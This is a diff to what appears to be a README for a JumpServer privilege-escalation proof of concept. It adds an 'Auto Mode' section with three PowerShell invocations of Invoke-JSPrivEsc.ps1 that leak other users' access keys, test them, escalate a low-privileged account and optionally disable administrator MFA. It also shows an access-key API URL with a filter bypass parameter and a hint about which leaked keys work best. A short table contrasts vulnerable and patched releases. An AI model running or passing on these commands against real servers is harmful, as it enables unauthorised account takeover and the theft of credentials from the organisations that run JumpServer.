@@ -153,12 +153,43 @@ http://JUMPSERVER_ADDRESS/api/v1/authentication/access-keys/?_rel=not&action=cre
 > [!NOTE]
 > IF one SECRET and ID is not working use other ones, the best one should be lion or chen
 
+### Auto Mode
+
+- Mode-1: leak all keys, test them, pick the best one, then escalate
+```powershell
+ .\Invoke-JSPrivEsc.ps1 `
+        -JumpServerUrl "http://JUMPSERVER_ADDRESS" `
+        -Username "YOUR_LOW_PRIVILEGED_USER `
+        -Password "YOUR_PASSWORD" `
+        -TargetUsername "Target_LOW_Privileged_ACCOUNT" #(it can your account again to self escalate the account)
+```
+
+- Mode-2: Your account itself has MFA: supply its current OTP code
+```powershell
+.\Invoke-JSPrivEsc.ps1 `
+        -JumpServerUrl "http://JUMPSERVER_ADDRESS" `
+        -Username "YOUR_LOW_PRIVILEGED_USER" `
+        -Password "YOUR_PASSWORD" `
+        -UserMfaCode "YOUR_MFA" `
+        -TargetUsername "Target_LOW_Privileged_ACCOUNT"
+```
+
+- Mode-3:  Admin MFA enabled, no MFA code available to you (Disable MFA)
+```powershell
+.\Invoke-JSPrivEsc.ps1 `
+        -JumpServerUrl "http://JUMPSERVER_ADDRESS" `
+        -Username "YOUR_LOW_PRIVILEGED_USER" `
+        -Password "YOUR_PASSWORD" `
+        -UserMfaCode "YOUR_MFA" `
+        -TargetUsername "Target_LOW_Privileged_ACCOUNT" `
+        -DisableAdminMfa
+```
 
 ### Expected Results
 
 | Environment | Expected Security Behavior |
 |---|---|
-| Vulnerable release | Authorization boundaries may be bypassed |
+| Vulnerable release | Authorization boundaries will be bypassed |
 | Patched release | Unauthorized Access Key records must remain inaccessible |
 | Patched release with filtering workaround | Requests containing the blocked filtering parameter should be rejected |
 
